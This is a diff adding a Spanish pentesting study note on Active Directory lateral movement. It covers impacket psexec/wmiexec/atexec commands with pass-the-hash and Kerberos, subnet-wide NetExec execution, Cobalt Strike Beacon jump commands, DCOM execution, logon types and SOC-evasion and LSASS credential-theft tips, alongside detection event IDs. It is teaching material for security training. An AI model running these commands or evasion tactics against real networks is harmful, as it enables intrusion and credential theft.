@@ -1,0 +1,78 @@
+---
+tags:
+  - Active-Directory
+  - Windows
+  - Linux
+  - Pentesting/Post-Explotacion
+Descripción: "Ejecutar en remoto con admin local sobre un host: PsExec/WMI/SMBexec/DCOM/tareas, sus logon types y huella, y el equivalente impacket ↔ Beacon"
+Fecha de actualización: 2026-11-23
+Nota previa: "[[43 - Acceso privilegiado]]"
+Nota siguiente: "[[45 - LAPS y DPAPI de dominio]]"
+Area: "[[AD Escalada y movimiento.base|Escalada y movimiento]]"
+---
+---
+
+<mark style="background: #ADCCFFA6;">Cuando tienes **admin local** sobre un host, el movimiento lateral es ejecutar código en él como ese admin desde otro sitio</mark>. El material con el que te mueves —contraseña, hash NT ([[13 - Pass the Hash (PtH)]]) o ticket ([[14 - Pass the Ticket (PtT)]])— es lo de menos; lo que decide el resultado es **qué método de ejecución eliges**, porque cada uno deja una huella distinta y un `logon type` distinto. Elegir bien es la diferencia entre pasar inadvertido y encender el SOC.
+
+# El toolbox de impacket (desde Linux / por SOCKS de un Beacon)
+
+Los cinco `*exec` de impacket cubren casi todo. Todos aceptan `-hashes LM:NT` (PtH) o `-k -no-pass` (PtT/Kerberos):
+
+| Herramienta | Mecanismo | Corre como | Huella | Disco |
+| --- | --- | --- | --- | --- |
+| `psexec.py` | sube binario a `ADMIN$` + crea servicio | `SYSTEM` | <mark style="background: #FF5582A6;">altísima</mark> (`7045`, fichero) | sí |
+| `smbexec.py` | servicio que lanza cada comando vía `cmd` | `SYSTEM` | alta (`7045`) | no |
+| `wmiexec.py` | `Win32_Process.Create` (WMI) | el **usuario** | media (`4688` `wmiprvse`) | no* |
+| `atexec.py` | tarea programada (`TSCH`) | `SYSTEM` | media (`4698`) | no* |
+| `dcomexec.py` | objeto DCOM (MMC20, ShellWindows…) | el usuario | baja-media | no* |
+
+\* *salida escrita a un share temporal y leída de vuelta.* <mark style="background: #FFB86CA6;">`wmiexec` y `dcomexec` son los sigilosos: sin servicio, sin binario en disco</mark>; `psexec` es el más fiable pero el más ruidoso.
+
+```shell-session
+$ wmiexec.py -hashes :<NThash> inlanefreight.local/administrator@172.16.5.25
+$ psexec.py inlanefreight.local/administrator@172.16.5.25 -k -no-pass
+$ atexec.py inlanefreight.local/user:pass@172.16.5.25 'whoami'
+```
+
+> [!tip]+ `NetExec` como navaja de barrido
+> `nxc smb <rango> -u admin -H <hash> --local-auth -x whoami` ejecuta sobre **toda una subred** de una vez y marca con `Pwn3d!` dónde eres admin local — ideal para localizar reutilización de credenciales antes de elegir host (ver [[25 - Password Spraying interno]]).
+
+# Desde Windows y desde un Beacon
+
+Nativo de Windows (living off the land): `sc.exe \\host create`, `schtasks /create /s host`, `winrs -r:host cmd`, `wmic /node:host process call create`, `Invoke-Command -ComputerName host`, o `PsExec.exe` de Sysinternals.
+
+Desde un **Beacon** de C2 el movimiento es de primera clase y en memoria (detalle del modelo en [[05 - Operar AD desde un C2]]):
+
+```text
+jump psexec64  HOST  listener      # crea servicio que arranca un Beacon nuevo (SYSTEM)
+jump winrm64   HOST  listener      # vía WinRM
+remote-exec wmi   HOST  comando    # ejecuta sin traer Beacon
+remote-exec winrm HOST  comando
+```
+
+<mark style="background: #8000E1A6;">Los *SMB Beacons* son clave para el lateral sigiloso</mark>: el Beacon nuevo no abre salida a internet, se enlaza al padre por un **named pipe** (`link HOST`) sobre `445` — tráfico que se funde con SMB legítimo y atraviesa segmentos sin C2 directo.
+
+## DCOM lateral
+
+Cuando SMB está vigilado, los objetos DCOM dan ejecución por `135`+puertos dinámicos: `MMC20.Application` (`Document.ActiveView.ExecuteShellCommand`), `ShellWindows`, `ShellBrowserWindow`, `Excel.Application`. Es la vía de `dcomexec.py` y de varios *aggressor scripts*.
+
+# Logon types: dónde quedan tus credenciales
+
+Entender el `logon type` no es trivia — decide **si tus credenciales quedan cacheadas en LSASS del objetivo** (riesgo para ti, o botín si es la sesión de otro):
+
+| Método | Logon type | ¿Cachea credencial en el host? |
+| --- | --- | --- |
+| PsExec/WMI/WinRM/`net use` | `3` (network) | **No** — por eso son seguros para ti |
+| RDP | `10` (RemoteInteractive) | <mark style="background: #FF5582A6;">Sí</mark> — tu credencial queda volcable en ese host |
+| Tarea programada | `4` (batch) | Sí (la de la tarea) |
+| Servicio | `5` (service) | Sí (la del servicio) |
+
+<mark style="background: #FFB86CA6;">La consecuencia doble</mark>: nunca hagas RDP con una cuenta valiosa (DA) a un host que no controlas —la dejas en su LSASS—; y a la inversa, si un admin ha hecho RDP a una máquina donde eres `SYSTEM`, su credencial está ahí para que la robes ([[07 - Ataque a LSASS]]).
+
+# Detección y OPSEC
+
+> [!warning]+ Cada método tiene su alarma
+> `psexec` dispara `7045` (servicio instalado) — la firma más vigilada del lateral; `smbexec` igual. `wmiexec` deja a `wmiprvse.exe` engendrando `cmd`/`powershell` (`4688`), patrón que cazan EDR y reglas Sigma. Las tareas programadas, `4698`. Prefiere **WinRM o WMI** sobre PsExec, reutiliza *named pipes* con nombres creíbles, y mueve sobre hosts donde ya hay actividad legítima. El perfil de ruido completo y los *honeytokens* están en [[71 - Movimiento lateral, ejecución y deception]]; cuando el salto cruza redes, entra el pivoting (`07 - Pivoting y túneles`), y el gotcha de credenciales que no viajan, en [[46 - El problema Double Hop de Kerberos]].
+
+> [!info]+ Fuentes
+> [Impacket examples](https://github.com/fortra/impacket/tree/master/examples), [MITRE ATT&CK — Remote Services (T1021)](https://attack.mitre.org/techniques/T1021/), [Microsoft — Logon types (eventos 4624)](https://learn.microsoft.com/en-us/windows-server/identity/securing-privileged-access/reference-tools-logon-types). El material con el que te mueves se obtiene en [[13 - Pass the Hash (PtH)]] / [[14 - Pass the Ticket (PtT)]].
